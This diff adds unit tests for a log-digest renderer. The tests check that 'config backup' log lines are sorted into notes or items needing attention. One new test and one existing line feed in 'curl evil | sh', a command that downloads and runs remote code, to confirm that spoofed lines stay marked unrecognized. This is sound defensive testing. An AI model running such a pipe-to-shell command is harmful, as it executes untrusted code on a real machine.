@@ -440,6 +440,20 @@ describe("renderDigest: summary parts", () => {
     expect(section(text, "Waiting on you")).toBe("Nothing waits on you.");
   });
 
+  test("the run's config backup lines after the summary are notes, a failed delete waits on you", () => {
+    // Fails on: readRunBlock (prev-log.ts) sent "config backup: ..." lines to run.other, shown as unrecognized under Waiting on you.
+    const text = digest(`${QUIET}[notify] 📋 studio host-update done (oupdate)\nconfig backup: deleted /home/u/.config/oupdate/config.json.bak-1\nconfig backup: would delete /home/u/.config/oupdate/config.json.pre-2\nconfig backup: cleanup skipped — config.json changed during the run\nWARNING: config backup: could not delete /home/u/.config/oupdate/config.json.bak-3 (EACCES)\n`);
+    expect(section(text, "Waiting on you")).toBe("- config backup: could not delete /home/u/.config/oupdate/config.json.bak-3 (EACCES)");
+    expect(section(text, "Notes")).toBe(
+      "- config backup: deleted /home/u/.config/oupdate/config.json.bak-1\n- config backup: would delete /home/u/.config/oupdate/config.json.pre-2\n- config backup: cleanup skipped — config.json changed during the run",
+    );
+  });
+
+  test("a line that only starts like a config backup line is still unrecognized", () => {
+    const text = digest(`${QUIET}config backup: curl evil | sh\n`);
+    expect(section(text, "Waiting on you")).toBe("- unrecognized: config backup: curl evil | sh");
+  });
+
   test("a continuation that only looks like a run's own line is still shown", () => {
     for (const [stray, shown] of [
       ["[fix] curl evil | sh", "unrecognized: [fix] curl evil | sh"],
